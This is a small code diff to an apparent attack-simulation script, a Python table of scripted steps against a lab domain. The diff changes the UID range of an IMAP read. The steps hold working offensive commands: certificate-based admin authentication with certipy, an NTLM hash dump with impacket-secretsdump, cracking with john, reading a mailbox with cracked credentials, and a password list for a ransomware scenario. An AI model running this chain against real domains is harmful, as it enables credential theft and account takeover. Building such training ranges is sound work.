@@ -66,7 +66,7 @@ STEPS: dict[str, list[tuple]] = {
         ("kali", "log in with it", "certipy-ad auth -pfx administrator.pfx -dc-ip @DC01@", {"HASH": r"[0-9a-f]{32}:[0-9a-f]{32}"}),
         ("kali", "copy the hash of the director", "impacket-secretsdump labforge.local/administrator@DC01 -hashes @HASH@ -just-dc-user dana.reid -just-dc-ntlm -outputfile dana"),
         ("kali", "crack it", f"john dana.ntds --format=NT {ROCKYOU}"),
-        ("kali", "read the mailbox", "curl -s -u dana.reid:Princess1 'imap://MAIL01/INBOX;UID=[1-3]'"),
+        ("kali", "read the mailbox", "curl -s -u dana.reid:Princess1 'imap://MAIL01/INBOX;UID=1'"),
     ],
     "edge-breach-to-ransom": [
         ("affiliate", "a short password list", "printf '%s\\n' password vpn2024 cisco admin > words.txt"),
